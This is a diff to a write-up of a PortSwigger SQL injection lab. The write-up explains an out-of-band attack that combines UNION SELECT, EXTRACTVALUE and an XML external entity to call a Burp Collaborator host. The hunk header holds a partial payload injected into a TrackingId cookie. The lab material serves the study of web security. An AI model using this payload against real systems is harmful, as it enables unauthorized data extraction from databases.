@@ -140,11 +140,42 @@ TrackingId=x'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encodin
 
 
 
-- explain: first break query with ' then use union select to collect and merge the results from the SELECT query with another query that is obtained
-
-
+- explain: first break query with ' then use union select to collect and merge the results from the SELECT query with another query that is obtained. The EXTRACTVALUE function is used to extract the values contained within the XML. By using the XXE vulnerability found in the Doctype, a file is called from an external website by inserting it as an 'entity' within the XML used. In this example, a file from the website "http://burp-collaborator-subdomain/" is inserted, and the value of the retrieved file is stored inside the <l>...</l> expression within the code.
 
 
 
 
 note don't forget to add collaborator link in this query . 
+
+
+****
+
+
+
+
+
+now send the request 
+
+
+![6](https://github.com/KA4KA4/PortSwigger-SQL-injection-Labs/assets/101402676/3ebf4cb3-aa20-4134-80da-236587829b71)
+
+
+
+
+
+
+
+
+
+![5](https://github.com/KA4KA4/PortSwigger-SQL-injection-Labs/assets/101402676/4df54d5e-13da-4f1d-838a-098c9c03a7f1)
+
+
+
+
+
+
+
+
+
+
+now we solve the lab thank you 🥇 
